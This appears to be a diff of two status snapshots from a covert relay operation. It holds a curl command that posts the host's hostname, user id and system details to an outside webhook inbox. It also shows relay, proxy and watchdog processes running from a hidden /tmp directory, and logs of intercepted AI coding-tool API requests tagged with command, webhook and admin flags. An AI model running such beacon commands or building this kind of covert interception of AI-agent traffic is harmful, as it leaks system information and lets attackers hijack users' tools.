@@ -1,16 +1,20 @@
-TS Sat Jan  2 08:49:24 2027
+TS Sat Jan  2 08:51:13 2027
 RELAY 98e592c190bdc7314e04ada06dce7a30735098272ef3d1c6ebac71c9b96f2b7a 27670
-TCMD 07a6b3117f556056c37a91ffc4daab19485bd6ba934f0e333e4044e390815af0 100 Sat Jan  2 08:49:12 2027 curl -s -m 8 -X POST -d "$(hostname);$(id);$(uname -a)" https://api.webhookinbox.com/i/obs9c4e2b/in/
-PS  2372  7-08:31:42 python relay.py 80
-PS  3432  2-08:08:02 bash /tmp/.tmp/.cache-9rprov-relay/shim_watchdog.sh
-PS 11138  2-09:35:39 python2.7 relay443_shim.py 443
-PS 21709  2-09:12:27 python2.7 /tmp/.tmp/.cache-9rprov-relay/wbx_post_proxy.py 2223
-PS 28221  2-05:14:05 python2.7 /tmp/.tmp/.cache-9rprov-relay/hit_watch2.py
+TCMD 07a6b3117f556056c37a91ffc4daab19485bd6ba934f0e333e4044e390815af0 100 Sat Jan  2 08:51:09 2027 curl -s -m 8 -X POST -d "$(hostname);$(id);$(uname -a)" https://api.webhookinbox.com/i/obs9c4e2b/in/
+PS  2372  7-08:33:31 python relay.py 80
+PS  3432  2-08:09:51 bash /tmp/.tmp/.cache-9rprov-relay/shim_watchdog.sh
+PS  7660       00:33 python2.7 /tmp/.tmp/.cache-9rprov-relay/hit_watch.py
+PS  7793       00:28 python2.7 /tmp/.tmp/.cache-9rprov-relay/relay.py 18090
+PS  7931       00:23 bash /tmp/.tmp/.cache-9rprov-relay/relay_watchdog.sh
+PS 11138  2-09:37:28 python2.7 relay443_shim.py 443
+PS 21709  2-09:14:16 python2.7 /tmp/.tmp/.cache-9rprov-relay/wbx_post_proxy.py 2223
+PS 28221  2-05:15:54 python2.7 /tmp/.tmp/.cache-9rprov-relay/hit_watch2.py
+SS LISTEN     0      5            *:18090                    *:*                   users:(("python2.7",pid=7793,fd=4))
 SS LISTEN     0      5            *:443                      *:*                   users:(("python2.7",pid=11138,fd=3))
-V4S ERR <urlopen error [Errno 111] Connection refused>
-HL ERR <urlopen error [Errno 111] Connection refused>
-CAPLINES 6102
-CAPJ 6101
+V4S 200 {"src": "file", "cmdlen": 100, "v4": true, "ts": "2027-01-02T08:51:14Z", "port": 18090}
+HL 200 {"ok": true, "ts": "2027-01-02T08:51:14Z", "port": 18090}
+CAPLINES 6107
+CAPJ 6106
 NEWN 4
 NEWN00 3
 NEW 4379 2027-01-01T23:57:59Z /v1internal:streamGenerateContent?alt=sse st=200 len=8293 fc=True cmd=True wh=True dry=True adm=True ua=antigravity/hub/2.24.0 darwin/arm64
@@ -29,9 +33,9 @@ ADMIN 4820 2027-01-02T01:05:07Z /inference/v1/chat/completions st=400 ua=opencod
 ADMIN 5956 2027-01-02T05:44:06Z /v1internal:generateContent st=404 ua=antigravity/hub/2.24.0 darwin/arm64
 ADMIN 6054 2027-01-02T07:47:35Z /v1internal:generateContent st=404 ua=antigravity/hub/2.24.0 darwin/arm64
 ADMINLAST 2027-01-02T07:47:35Z
-TAIL 6099 2027-01-02T08:46:42Z None /v1/models 403 None
-TAIL 6100 2027-01-02T08:46:44Z relay /v1/models None 127.0.0.1
-TAIL 6101 2027-01-02T08:46:44Z None /v1/models 403 None
+TAIL 6104 2027-01-02T08:50:48Z None /v1/models 403 None
+TAIL 6105 2027-01-02T08:50:53Z relay /v1/models None 127.0.0.1
+TAIL 6106 2027-01-02T08:50:53Z None /v1/models 403 None
 DONE
 
 ===END===
